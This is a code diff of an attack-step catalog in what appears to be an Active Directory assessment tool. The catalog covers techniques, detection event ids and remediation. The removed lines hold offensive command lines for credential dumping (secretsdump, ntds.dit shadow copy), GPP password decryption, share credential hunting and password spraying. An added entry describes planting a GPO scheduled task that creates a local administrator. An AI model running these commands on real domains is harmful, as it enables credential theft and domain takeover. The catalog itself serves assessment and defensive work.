@@ -37,9 +37,15 @@ from __future__ import annotations
 import re
 from dataclasses import dataclass, field, replace
 from functools import lru_cache
-from typing import Any, Iterable, Literal
+from typing import Any, Iterable, Literal, Mapping
 
 from adscan_core.adcs_relations import is_adcs_relation
+from adscan_core.reporting.arrival_class import arrival_step_summary
+from adscan_core.reporting.i18n import tr
+from adscan_core.reporting.i18n.formatting import fill_slots, join_sentences
+from adscan_core.reporting.i18n.languages import SOURCE_LANGUAGE
+from adscan_core.reporting.runbook_model import substitute_powershell_value
+import adscan_internal.services.attack_step_prose as _prose
 from adscan_core.reporting.principal_display import (
     declares_node_identities as _declares_node_identities,
 )
@@ -217,8 +223,30 @@ class AttackStepCatalogEntry:
     compromise_effort: CompromiseEffort
     category: str
     description: str
+    # A relation a DISCOVERY phase proves and records (a credential found in a
+    # share file, in Group Policy, in a directory attribute), with no technique
+    # of its own to run inside a route. The value names that phase in client
+    # prose. Inside a route such a step is reused when it is already proven,
+    # re-verified from the stored credential when it is not, and otherwise says
+    # that the phase proved it, never "not implemented". Every producer that
+    # can record a step as ``success`` must name a relation that is supported
+    # or producer-proven
+    # (``tests/unit/services/test_producer_relations_are_executable_or_producer_proven.py``).
+    producer_proven: str = ""
     vuln_key: str | None = None
     remediation_complexity: str = "medium"  # low | medium | high | very_high
+    # NOT the SSOT for remediation CONTENT. Remediation prose/options/commands are
+    # authored ONCE, anchored to the FINDING (VULN_CATALOG, keyed by ``vuln_key``)
+    # and read through ``resolve_technique_prose`` — the plan, the report and the
+    # step-knowledge DEEP remediation all come from there. ``remediation_effort``
+    # (terse line) and ``remediation_steps`` (templated per-edge bullets) are a
+    # legacy terse layer kept only for the ranking / terse-view consumers
+    # (``attack_surface_analysis``, ``technique_priority``, the web attack-paths
+    # page). Do NOT treat them as the source of a client-facing fix, and do NOT
+    # route the plan lever content to them. Retiring them into a finding-derived
+    # view is the staged follow-up in
+    # ``docs/superpowers/specs/2026-11-28-remediation-content-single-ssot.md``.
+    # Doctrine: CLAUDE.md § "Remediation content is ONE SSOT".
     remediation_effort: str = ""
     can_fully_mitigate: bool = True
     mitre_technique_id: str | None = None  # e.g. "T1558.003"
@@ -421,6 +449,7 @@ def _entry(
     compromise_effort: CompromiseEffort = "other",
     category: str,
     description: str,
+    producer_proven: str = "",
     vuln_key: str | None = None,
     remediation_complexity: str = "medium",
     remediation_effort: str = "",
@@ -455,6 +484,7 @@ def _entry(
         compromise_effort=compromise_effort,
         category=category,
         description=description,
+        producer_proven=str(producer_proven or "").strip(),
         vuln_key=vuln_key,
         remediation_complexity=remediation_complexity,
         remediation_effort=remediation_effort,
@@ -500,6 +530,63 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         # No MITRE — pure graph context node, not an attack technique
         bh_native=True,
         bh_cypher_names=("MemberOf",),
+    ),
+    _entry(
+        # A GPO linked to a domain, site or OU applies to the objects under it.
+        # The hop is structural (the engine traverses it like MemberOf): the
+        # executable step is the control over the GPO that precedes it, so it
+        # is context, never an unimplemented technique.
+        "gplink",
+        support_kind="context",
+        support_reason="Context only (Group Policy link expansion); not executed",
+        compromise_semantics="context_only",
+        compromise_effort="none",
+        category="context",
+        description="Group Policy link: the GPO applies to the objects under the linked container",
+        remediation_complexity="medium",
+        remediation_effort=(
+            "Unlink the GPO from the container, or remove the write rights on the GPO "
+            "from principals outside the policy administrators."
+        ),
+        can_fully_mitigate=True,
+        bh_native=True,
+        bh_cypher_names=("GPLink",),
+    ),
+    _entry(
+        # The reach edge a writable GPO carries to each computer it applies to.
+        # The executable step: plant an item-targeted Immediate Scheduled Task
+        # on the GPO (scoped to one computer) whose payload creates a local
+        # administrator ADscan knows the secret of, wait for that computer's next
+        # policy refresh, and confirm the account by authenticating to the host
+        # as it. Confirmed, this is local-administrator access on the computer.
+        "gpoimmediatetask",
+        support_kind="supported",
+        support_reason=(
+            "Plant an item-targeted Immediate Scheduled Task on the writable GPO, "
+            "scoped to one computer, and confirm the local administrator it creates"
+        ),
+        compromise_semantics="access_capability_only",
+        compromise_effort="medium",
+        category="lateral_movement",
+        description=(
+            "Local administrator access on a computer a writable Group Policy "
+            "object applies to"
+        ),
+        remediation_complexity="medium",
+        remediation_effort=(
+            "Remove write rights on the Group Policy object from principals outside "
+            "the policy administrators, or unlink it from the container so it no "
+            "longer applies to the computer."
+        ),
+        can_fully_mitigate=True,
+        mitre_technique_id="T1484.001",
+        mitre_technique_name="Domain or Tenant Policy Modification: Group Policy Modification",
+        # SYSVOL file write + gpt.ini/LDAP versionNumber bump (5136/5145), then
+        # the task runs as SYSTEM at the target's next gpupdate (4698/4702),
+        # creating and group-adding the local account (4720/4732).
+        detection_event_ids=("5136", "5145", "4698", "4702", "4720", "4732"),
+        bh_cypher_names=("GPOImmediateTask",),
+        execution_target_access_requirement="computer_reachable",
     ),
     _entry(
         "privilegedgroupcontrol",
@@ -573,12 +660,16 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         mitre_technique_id="T1543.003",
         mitre_technique_name="Create or Modify System Process: Windows Service",
         # ServerLevelPluginDll abuse points the DNS service at an attacker DLL.
-        # The DNS Server service logs the plugin load outcome as DNS-Server-
-        # Service 150 (could not load or initialize the plug-in DLL) and
-        # 770 / 771 (plug-in DLL failure), and with registry auditing enabled
-        # the write to the ServerLevelPluginDll value itself is 4657.
-        # Source: https://detection.fyi/sigmahq/sigma/windows/builtin/dns_server/win_dns_server_susp_server_level_plugin_dll/
-        detection_event_ids=("150", "770", "771", "4657"),
+        # Only ids Microsoft documents are declared:
+        # * 150 (Microsoft-Windows-DNS-Server-Service, DNS_EVENT_PLUGIN_INIT_FAILED,
+        #   "could not load or initialize the plug-in DLL"): a DLL without the
+        #   plug-in exports fails here, so it flags the attempt, not a load.
+        #   https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc735829(v=ws.10)
+        # * 4657 (registry value modified, with a SACL on the DNS Parameters
+        #   key): the write to ServerLevelPluginDll itself.
+        # 770 and 771 were dropped (2026-11-17): only third-party rules name
+        # them, and no Microsoft page states what they record.
+        detection_event_ids=("150", "4657"),
     ),
     _entry(
         "preparerodccredentialcaching",
@@ -1057,7 +1148,16 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         "timeroasting",
         support_kind="supported",
         execution_determinism="probabilistic",
-        support_reason="Extract and crack MS-SNTP machine-account material",
+        support_reason=(
+            "ADscan requests MS-SNTP material for machine accounts from a domain "
+            "controller and recovers the account password offline. The time-service "
+            "review runs it and records the step (recovered, or held and not "
+            "recovered); inside a route the recovered credential is reused or "
+            "verified again, and the request is not sent a second time."
+        ),
+        # The technique is the time-service review's (cli/timeroast.py plus the
+        # password-recovery outcome seam); a route has nothing of its own to run.
+        producer_proven="the time-service password review",
         source_context_requirement="none",
         category="credential_access",
         description="Offline crack MS-SNTP challenge material from machine accounts",
@@ -1084,10 +1184,13 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "HasShadowCredentials",
-        support_kind="supported",
+        support_kind="unsupported",
         support_reason=(
-            "Object already has msDS-KeyCredentialLink. Authenticate via PKINIT "
-            "to retrieve NT hash without knowing the account password"
+            "Detected and mapped (the object already carries an "
+            "msDS-KeyCredentialLink entry). Signing in through it needs the private "
+            "key of whoever registered it, which the assessment does not hold, so "
+            "the path engine never places it in a route; it is reported as the "
+            "existing key credential finding. Not executed as an attack-path step."
         ),
         compromise_semantics="direct_target_compromise",
         compromise_effort="low",
@@ -1212,10 +1315,11 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         ),
         remediation_complexity="medium",
         remediation_effort=(
-            "Remove SeImpersonatePrivilege from the SQL Server service account "
-            "(configure the service to run as a least-privilege named account rather than "
-            "NETWORK SERVICE or LocalSystem). Note: even after removal, the token theft "
-            "technique (MssqlTokenTheftEscalation) may still apply. See that step."
+            "Remove the ability to run operating-system commands through SQL Server: "
+            "minimise sysadmin membership, revoke EXECUTE on xp_cmdshell and its proxy "
+            "account, and keep xp_cmdshell and CLR integration disabled. Removing "
+            "SeImpersonatePrivilege from the service account alone is not sufficient: "
+            "the token theft technique still reaches SYSTEM."
         ),
         can_fully_mitigate=True,
         mitre_technique_id="T1134.001",
@@ -1339,13 +1443,18 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         ),
         remediation_complexity="low",
         remediation_effort=(
-            "Disable OS command execution on the instance: "
-            "EXEC sp_configure 'xp_cmdshell', 0; RECONFIGURE. "
-            "Restrict sysadmin membership to the minimum set of accounts, and run the "
-            "SQL Server service under a low-privilege account. "
-            "For linked servers, map the remote login to a least-privilege account "
-            "rather than a sysadmin login."
+            "Close the way in first: remove sysadmin from every login that does not "
+            "administer the server, map a linked server's remote login to an account "
+            "that is not sysadmin, revoke EXECUTE on xp_cmdshell in the master "
+            "database, and remove the xp_cmdshell proxy credential where present. "
+            "Disabling xp_cmdshell (EXEC sp_configure 'xp_cmdshell', 0; RECONFIGURE) "
+            "does not stop a sysadmin, who can enable it again at will; keep it "
+            "disabled as defense in depth and alert on the change. Run the SQL Server "
+            "service under a low-privilege account to limit what a command can reach."
         ),
+        # Honest for the FIRST action: removing sysadmin (and EXECUTE / the proxy)
+        # from the logins that reach the server closes the route for them. Disabling
+        # xp_cmdshell alone would not, and the copy says so.
         can_fully_mitigate=True,
         mitre_technique_id="T1059",
         mitre_technique_name="Command and Scripting Interpreter",
@@ -1362,13 +1471,15 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "mssql_openrowset_bulk_read",
-        support_kind="supported",
+        support_kind="unsupported",
         support_reason=(
-            "ADMINISTER BULK OPERATIONS on the SQL instance (sysadmin, the "
-            "bulkadmin fixed server role, or an explicit grant, either directly or "
-            "as the mapped login of a linked server) allows reading arbitrary "
-            "files the SQL Server service account can reach, without any "
-            "operating-system command-execution surface."
+            "Detected and mapped (ADMINISTER BULK OPERATIONS on the SQL instance: "
+            "sysadmin, the bulkadmin fixed server role, or an explicit grant, "
+            "directly or as the mapped login of a linked server). It is a file "
+            "read as the SQL Server service account, with no operating-system "
+            "command execution, so the path engine never places it in a route; "
+            "a non-sysadmin holder is reported as the bulk-operations finding. "
+            "Not executed as an attack-path step."
         ),
         compromise_semantics="credential_access_only",
         compromise_effort="low",
@@ -1835,8 +1946,9 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         source_tier_gated=True,
         remediation_complexity="high",
         remediation_effort=(
-            "Enforce HTTPS and EPA on ICPR/RPC endpoint for the CA. "
-            "Disable insecure transport for certificate enrollment."
+            "Set the IF_ENFORCEENCRYPTICERTREQUEST flag on the CA so its RPC (ICPR) "
+            "enrollment interface accepts only encrypted requests, then restart the "
+            "certificate service."
         ),
         can_fully_mitigate=True,
         mitre_technique_id="T1649",
@@ -3067,8 +3179,13 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
     ),
     _entry(
         "passwordinshare",
-        support_kind="unsupported",
-        support_reason="Not implemented yet in ADscan",
+        support_kind="supported",
+        support_reason=(
+            "ADscan finds a credential stored in a file on a readable share and "
+            "confirms it is a working login for the account. Inside a route the "
+            "confirmed credential is reused, or the stored value is verified again."
+        ),
+        producer_proven="the share content review",
         compromise_semantics="direct_target_compromise",
         compromise_effort="low",
         category="entry_vector",
@@ -3085,13 +3202,20 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         # share access in this catalog is seen (ReadShare, FullControlShare):
         # 5140 records the connection to the share and 5145 the file-level
         # access, which carries the relative path of the file that held them.
-        detection_event_ids=("5140", "5145"),
+        # Confirming the recovered credential is a sign-in (4624 / 4625 over
+        # NTLM, 4768 / 4771 over Kerberos).
+        detection_event_ids=("5140", "5145", "4624", "4625", "4768", "4771"),
         bh_cypher_names=("PasswordInShare",),
     ),
     _entry(
         "passwordinfile",
-        support_kind="unsupported",
-        support_reason="Not implemented yet in ADscan",
+        support_kind="supported",
+        support_reason=(
+            "ADscan finds a credential stored in a file on a host it can read and "
+            "confirms it is a working login for the account. Inside a route the "
+            "confirmed credential is reused, or the stored value is verified again."
+        ),
+        producer_proven="the host file review",
         compromise_semantics="direct_target_compromise",
         compromise_effort="low",
         category="entry_vector",
@@ -3108,14 +3232,21 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         # credential dumps are hunted on (DumpLSA, DumpDPAPI): 4656 for the
         # handle request and 4663 for the read, both subject to object-access
         # auditing on the file, plus 5145 when the artifact is reached over an
-        # administrative share rather than locally.
-        detection_event_ids=("4656", "4663", "5145"),
+        # administrative share rather than locally. Confirming the recovered
+        # credential is a sign-in (4624 / 4625, 4768 / 4771).
+        detection_event_ids=("4656", "4663", "5145", "4624", "4625", "4768", "4771"),
         bh_cypher_names=("PasswordInFile",),
     ),
     _entry(
         "gpppassword",
         support_kind="supported",
-        support_reason="Harvest and decrypt a Group Policy Preferences cpassword from SYSVOL",
+        support_reason=(
+            "ADscan recovers a password stored in Group Policy Preferences on the "
+            "domain's policy share and confirms it is a working login for the account. "
+            "Inside a route the confirmed credential is reused, or the stored value is "
+            "verified again."
+        ),
+        producer_proven="the Group Policy credential review",
         compromise_semantics="direct_target_compromise",
         compromise_effort="low",
         category="entry_vector",
@@ -3159,9 +3290,9 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         "WriteShare",
         support_kind="unsupported",
         support_reason=(
-            "Detected and mapped (GENERIC_WRITE on a share, derived from "
-            "maximal-access, never from a test write). Not executed as an "
-            "attack-path step."
+            "Detected and mapped (GENERIC_WRITE on a share, derived from the "
+            "share and NTFS permissions, never from a test write). Not executed "
+            "as an attack-path step."
         ),
         compromise_semantics="access_capability_only",
         compromise_effort="low",
@@ -3182,9 +3313,9 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         "FullControlShare",
         support_kind="unsupported",
         support_reason=(
-            "Detected and mapped (GENERIC_ALL on a share, derived from "
-            "maximal-access, never from a test write). Not executed as an "
-            "attack-path step."
+            "Detected and mapped (GENERIC_ALL on a share, derived from the "
+            "share and NTFS permissions, never from a test write). Not executed "
+            "as an attack-path step."
         ),
         compromise_semantics="access_capability_only",
         compromise_effort="low",
@@ -3209,6 +3340,7 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
             "over LDAP and recovers any plaintext credential stored there, then "
             "verifies it against the domain to confirm a working login."
         ),
+        producer_proven="the directory description review",
         compromise_semantics="direct_target_compromise",
         compromise_effort="low",
         category="entry_vector",
@@ -3425,6 +3557,10 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
         "PoisonCaptureNtlmv2Crack",
         support_kind="supported",
         execution_determinism="probabilistic",
+        # A capture needs a victim to ask for a name on the segment: the
+        # background capture job and the password-recovery outcome seam record
+        # the step (``poisoning_crack_routes``); a route cannot trigger it.
+        producer_proven="the broadcast capture and its password recovery",
         support_reason=(
             "A rogue name-resolution service on the victim's local broadcast segment "
             "answered a lookup, captured the victim user's NetNTLMv2 authentication, "
@@ -3444,7 +3580,7 @@ _CATALOG_ENTRIES: tuple[AttackStepCatalogEntry, ...] = (
             "the user's cleartext password, converting a wire capture into a usable "
             "domain credential without any prior access."
         ),
-        vuln_key="smb_relay_targets",
+        vuln_key="llmnr_nbtns_poisoning",
         source_tier_gated=False,
         remediation_complexity="low",
         remediation_effort=(
@@ -3731,6 +3867,19 @@ def _relation_lookup_key(relation: str) -> str:
     return re.sub(r"[^a-z0-9]+", "", str(relation or "").strip().lower())
 
 
+def relation_dispatch_key(relation: str) -> str:
+    """The ONE spelling a relation is compared under where it is dispatched.
+
+    A relation has two names: the one the graph writes (``XpCmdshell``,
+    ``MssqlSeImpersonateEscalation``) and this catalog's key (``xp_cmdshell``,
+    ``mssql_seimpersonate_escalation``). Both, and any other casing or
+    punctuation, reduce to the same lower-case alphanumeric key
+    (``xpcmdshell``). The step dispatcher and the support maps compare under it,
+    so a second spelling never needs a second arm.
+    """
+    return _relation_lookup_key(relation)
+
+
 @lru_cache(maxsize=None)
 def normalize_relation(relation: str) -> str:
     """Normalize relation names for robust catalog lookups.
@@ -3886,6 +4035,44 @@ def required_context_for_relation(relation: str) -> str:
     )
 
 
+def step_finding_key(relation: str) -> str:
+    """The finding a step of ``relation`` is an instance of (``""`` when none).
+
+    The catalog entry's ``vuln_key`` first. A few credential steps carry no
+    ``vuln_key`` on purpose (``passwordinshare``, ``userdescription``,
+    ``gpppassword``, ``ldapanonymousbind``: their finding is emitted by the scan's
+    own detector, never derived from the edge, so the edge classifier must not
+    treat them as exploitation edges). For those the finding is the declared join
+    ``VULN_CATALOG_STEP_RELATIONS`` (finding -> relation), read in reverse.
+
+    Read-side only: this answers "which finding is this step" for a surface that
+    groups steps under findings (the remediation screens). It never feeds edge
+    classification or finding production.
+    """
+    entry = get_attack_step_entry(relation)
+    key = str(entry.vuln_key or "").strip() if entry is not None else ""
+    if key:
+        return key
+    return _declared_step_findings().get(normalize_relation(relation), "")
+
+
+@lru_cache(maxsize=1)
+def _declared_step_findings() -> dict[str, str]:
+    """relation -> finding for the steps whose catalog entry names no finding."""
+    from adscan_core.reporting.vuln_catalog_meta import (  # noqa: PLC0415
+        VULN_CATALOG_STEP_RELATIONS,
+    )
+
+    out: dict[str, str] = {}
+    for finding, relation in VULN_CATALOG_STEP_RELATIONS.items():
+        rel = normalize_relation(relation)
+        entry = ATTACK_STEP_CATALOG.get(rel)
+        if entry is not None and str(entry.vuln_key or "").strip():
+            continue
+        out.setdefault(rel, finding)
+    return out
+
+
 def finding_refs_for_technique(
     relation: str, domains: Iterable[str]
 ) -> list[dict[str, str]]:
@@ -3918,6 +4105,21 @@ def normalize_execution_relation(relation: str) -> str:
 def list_attack_step_entries() -> list[AttackStepCatalogEntry]:
     """Return all catalog entries sorted by relation."""
     return [ATTACK_STEP_CATALOG[key] for key in sorted(ATTACK_STEP_CATALOG.keys())]
+
+
+def get_producer_proven_relations() -> dict[str, str]:
+    """``{relation: the discovery phase that proves it}`` for producer-proven steps.
+
+    Keyed by the catalog key and by its punctuation-stripped lookup form, like
+    :func:`get_relation_notes_by_support_kind`.
+    """
+    out: dict[str, str] = {}
+    for relation, entry in ATTACK_STEP_CATALOG.items():
+        if not entry.producer_proven:
+            continue
+        out[relation] = entry.producer_proven
+        out.setdefault(relation.replace("_", ""), entry.producer_proven)
+    return out
 
 
 def get_relation_notes_by_support_kind(support_kind: SupportKind) -> dict[str, str]:
@@ -4116,12 +4318,10 @@ def get_bh_native_acl_cypher_names() -> frozenset[str]:
 def get_bh_cypher_relation_types() -> tuple[str, ...]:
     """Return BH CE Cypher relationship type names for all catalog entries that have them.
 
-    Includes both BH-native edges and ADscan opengraph edges (e.g. Kerberoasting,
-    ASREPRoasting, PasswordSpray, UserAsPass, BlankPassword, ComputerPre2k)
-    that ADscan writes into BH CE via opengraph sync.
-
-    Use this to build the ``[:TypeA|TypeB|...*1..N]`` filter in attack-path
-    Cypher queries so the query is automatically kept in sync with the catalog.
+    Includes both BH-native edge names and ADscan's own relation names (e.g.
+    Kerberoasting, ASREPRoasting, PasswordSpray, UserAsPass, BlankPassword,
+    ComputerPre2k). ADscan no longer writes to BloodHound CE: these names are
+    kept as the shared relation vocabulary of the native attack graph.
 
     Returns a sorted, deduplicated tuple of PascalCase type strings.
     """
@@ -4277,31 +4477,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "patch, so an old Groups.xml left in SYSVOL stays exploitable "
             "indefinitely."
         ),
-        "manual": (
-            "# Find and pull GPP XML files from SYSVOL (normally requires an authenticated "
-            "domain user; an unauthenticated null/guest SMB session can expose it too):\n"
-            "nxc smb {dc_ip} -u <user> -p <password> -M gpp_password\n"
-            "#   (or manually) browse \\\\{domain}\\SYSVOL\\{domain}\\Policies\\...\\ "
-            "for Groups.xml / Services.xml / ScheduledTasks.xml / DataSources.xml / "
-            "Printers.xml / Drives.xml and read the cpassword attribute, then "
-            "decrypt it with the published GPP AES key:\n"
-            "gpp-decrypt <cpassword_blob>"
-        ),
-        "verify_windows": (
-            "Enumerate SYSVOL for leftover GPP files carrying a cpassword "
-            "attribute: any match means a credential is still exposed:\n"
-            "Get-ChildItem \\\\{domain}\\SYSVOL -Recurse -Include Groups.xml,"
-            "Services.xml,ScheduledTasks.xml,DataSources.xml,Printers.xml,"
-            "Drives.xml -ErrorAction SilentlyContinue | Select-String cpassword\n"
-            "# Confirm MS14-025 is applied so no NEW GPP password can be created:\n"
-            "Get-HotFix -Id KB2962486 -ErrorAction SilentlyContinue"
-        ),
-        "verify_linux": (
-            "Read-only SYSVOL scan for GPP files carrying a cpassword "
-            "attribute, no decryption performed:\n"
-            "nxc smb {dc_ip} -u <user> -p <password> -M gpp_password\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/group-policy-preferences"
-        ),
         "remediation": (
             "Find and remove every GPP XML file in SYSVOL that carries a cpassword field (Groups.xml, Services.xml, ScheduledTasks.xml, DataSources.xml, Printers.xml, Drives.xml).",
             "Confirm MS14-025 (KB2962486) is installed on all domain controllers so Group Policy Preferences can no longer be used to set a new password.",
@@ -4323,32 +4498,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "what it accumulates over time, so a credential dropped there "
             "years ago can still be live and usable today. "
             "{share_secret_access_clause}"
-        ),
-        "manual": (
-            "# Hunt shares for files that look like they carry credentials:\n"
-            "nxc smb {dc_ip} -u <user> -p <password> -M spider_plus --pattern "
-            "'*pass*,*cred*,*.kdbx,*.config,*.xml'\n"
-            "#   (or, where allowed, an unauthenticated null/guest session) "
-            "smbclient -N //{dc_ip}/<share>\n"
-            "# Read the matching file directly once located, e.g.:\n"
-            "smbclient //{dc_ip}/<share> -c 'get <path>'"
-        ),
-        "verify_windows": (
-            "List who currently holds read on the share and on the "
-            "underlying folder, and confirm the credential-less grantees "
-            "ADscan reported are gone:\n"
-            "Get-SmbShareAccess -Name <ShareName>\n"
-            'Get-Acl "<SharePath>" | Format-List\n'
-            "# Confirm the null-session policy is hardened:\n"
-            "Get-ItemProperty -Path "
-            "'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters' "
-            "-Name RestrictNullSessAccess,NullSessionShares"
-        ),
-        "verify_linux": (
-            "Read-only confirmation that the file is no longer reachable "
-            "with no credential:\n"
-            "smbclient -N //{dc_ip}/<share> -c 'get <path>'\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping"
         ),
         "remediation": (
             "{share_secret_access_removal}",
@@ -4379,36 +4528,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "misconfiguration is needed beyond the group membership itself. That is "
             "why Backup Operators is treated as a Tier-0 escalation-capable group: "
             "holding it is one well-known step away from owning the domain."
-        ),
-        "manual": (
-            "# Route 1 - remote registry hive dump (recover local SAM + LSA secrets, "
-            "incl. the DC machine-account key):\n"
-            "nxc smb {dc_ip} -u <user> -p <password> --sam --lsa\n"
-            "#   (or, Kerberos-only)  impacket-secretsdump -k -no-pass "
-            "{domain}/<user>@<dc_fqdn>\n"
-            "# Route 2 - read ntds.dit via a shadow copy, then extract offline.\n"
-            "#   On the DC (SeBackupPrivilege lets you copy files past their ACL):\n"
-            "#     diskshadow /s shadow.txt     # script creates a shadow, exposes it as a drive\n"
-            "#     robocopy <shadow_drive>:\\Windows\\NTDS . ntds.dit /b\n"
-            "#     reg save HKLM\\SYSTEM SYSTEM\n"
-            "#   Then extract every domain hash offline from the copies:\n"
-            "impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL"
-        ),
-        "verify_windows": (
-            "List who holds Backup Operators (recurse to catch nested groups) and "
-            "confirm the principal actually carries SeBackupPrivilege on a DC:\n"
-            "Get-ADGroupMember -Identity 'Backup Operators' -Recursive |\n"
-            "  Select-Object name, objectClass, distinguishedName\n"
-            "# On the domain controller, check the effective privilege token:\n"
-            "whoami /priv | findstr SeBackupPrivilege\n"
-            "# Inspect the group object directly if needed:\n"
-            "Get-ADGroup -Identity 'Backup Operators' -Properties Members"
-        ),
-        "verify_linux": (
-            "Read-only enumeration of Backup Operators membership over LDAP, no "
-            "privilege exercised:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> --groups 'Backup Operators'\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/ntds"
         ),
         "remediation": (
             "Audit Backup Operators membership with Get-ADGroupMember -Identity 'Backup Operators' -Recursive, then remove every account that is not a dedicated, monitored backup service identity: interactive admins and user accounts do not belong in this group.",
@@ -4442,34 +4561,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "directory returns every sAMAccountName. In this path {actor} uses "
             "that foothold against {target}."
         ),
-        "manual": (
-            "# Spray ONE password across a username list. Space the rounds under "
-            "the domain lockout threshold/observation window so no account locks.\n"
-            "# Kerberos pre-auth spray (quieter, AES-friendly, only an AS-REQ per "
-            "user):\n"
-            "kerbrute passwordspray -d {domain} --dc {dc_ip} users.txt 'Season2024!'\n"
-            "#   (or over SMB, continuing past the first hit):\n"
-            "nxc smb {dc_ip} -u users.txt -p 'Season2024!' --continue-on-success"
-        ),
-        "verify_windows": (
-            "Read the lockout policy so you know the spray window the attacker "
-            "must stay under:\n"
-            "Get-ADDefaultDomainPasswordPolicy | "
-            "Select-Object LockoutThreshold, LockoutObservationWindow, LockoutDuration\n"
-            "# Check for fine-grained password policies that override the default:\n"
-            "Get-ADFineGrainedPasswordPolicy -Filter *\n"
-            "# Review failed-logon events for the spray signature (many distinct "
-            "accounts, one source, one password, short window):\n"
-            "Get-WinEvent -FilterHashtable @{LogName='Security';Id=4625} -MaxEvents 200 |\n"
-            "  Select-Object TimeCreated, @{n='Account';e={$_.Properties[5].Value}}, "
-            "@{n='Source';e={$_.Properties[19].Value}}"
-        ),
-        "verify_linux": (
-            "Read-only: pull the domain password and lockout policy so you know "
-            "the safe spray window before testing anything:\n"
-            "nxc smb {dc_ip} -u <user> -p <password> --pass-pol\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/spraying"
-        ),
         "remediation": (
             "Enforce a strong password policy and ban common and seasonal passwords: where Azure AD Password Protection (or an on-prem banned-password list) is available, deploy it to reject values like Welcome1 and Summer2024!, and audit the current baseline with Get-ADDefaultDomainPasswordPolicy.",
             "Set a sane Account Lockout Policy via GPO (Computer Configuration > Policies > Windows Settings > Security Settings > Account Policies > Account Lockout Policy): a lockout threshold with an observation window long enough to blunt spraying, tuned against lockout-denial-of-service so a spray cannot trivially lock the whole directory.",
@@ -4496,37 +4587,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "never revisited, which is why it stays a dependable entry vector on "
             "large or loosely maintained directories. In this path {actor} uses "
             "that foothold against {target}."
-        ),
-        "manual": (
-            "# Try each account's own name as its password (user == pass) across "
-            "the whole user list.\n"
-            "# --no-bruteforce pairs line N of -u with line N of -p, so each "
-            "account is tested only with its own name (one attempt per account). "
-            "Space the rounds under the domain lockout threshold/observation "
-            "window so no account locks:\n"
-            "nxc smb {dc_ip} -u users.txt -p users.txt --no-bruteforce --continue-on-success\n"
-            "#   (quieter Kerberos pre-auth variant, only an AS-REQ per user):\n"
-            "kerbrute bruteuser -d {domain} --dc {dc_ip} --user-as-pass users.txt"
-        ),
-        "verify_windows": (
-            "Read the lockout policy so you know the window a spray must stay "
-            "under:\n"
-            "Get-ADDefaultDomainPasswordPolicy | "
-            "Select-Object LockoutThreshold, LockoutObservationWindow, LockoutDuration\n"
-            "# Surface the likely stale/service accounts this pattern tends to "
-            "hide on, for a targeted credential audit:\n"
-            "Get-ADUser -Filter {Enabled -eq $true} "
-            "-Properties PasswordLastSet, ServicePrincipalName |\n"
-            "  Select-Object SamAccountName, PasswordLastSet, ServicePrincipalName\n"
-            "# Review failed-logon events for the spray signature (many distinct "
-            "accounts, one source, one observation window):\n"
-            "Get-WinEvent -FilterHashtable @{LogName='Security';Id=4625} -MaxEvents 200"
-        ),
-        "verify_linux": (
-            "Read-only confirmation that each account's name is NOT accepted as "
-            "its password (--no-bruteforce tests user == pass only):\n"
-            "nxc smb {dc_ip} -u users.txt -p users.txt --no-bruteforce\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/spraying"
         ),
         "remediation": (
             "Enforce a password policy that rejects the username or account name as a password: where Azure AD Password Protection (or an on-prem banned-password list) is available, add the account-name and its common variants to the banned list, and audit the current baseline with Get-ADDefaultDomainPasswordPolicy.",
@@ -4557,35 +4617,34 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "hygiene, and in this path {actor} uses a value recovered this way "
             "against {target}."
         ),
-        "manual": (
-            "# Read the description/info attribute of every account over LDAP and "
-            "look for anything password-shaped:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -M user-desc\n"
-            "#   (or a raw LDAP read of the same attributes):\n"
-            'ldapsearch -x -H ldap://{dc_ip} -b "<baseDN>" "(description=*)" '
-            "sAMAccountName description info\n"
-            "# Then authenticate with any recovered value to confirm it works:\n"
-            "nxc smb {dc_ip} -u <recovered_user> -p <recovered_pass>"
-        ),
-        "verify_windows": (
-            "Enumerate accounts carrying a description or info value and review "
-            "each for anything password-shaped:\n"
-            'Get-ADUser -Filter {Description -like "*"} '
-            "-Properties Description, info |\n"
-            "  Select-Object SamAccountName, Description, info"
-        ),
-        "verify_linux": (
-            "Read-only read of the description/info attributes, no authentication "
-            "attempt made against recovered values:\n"
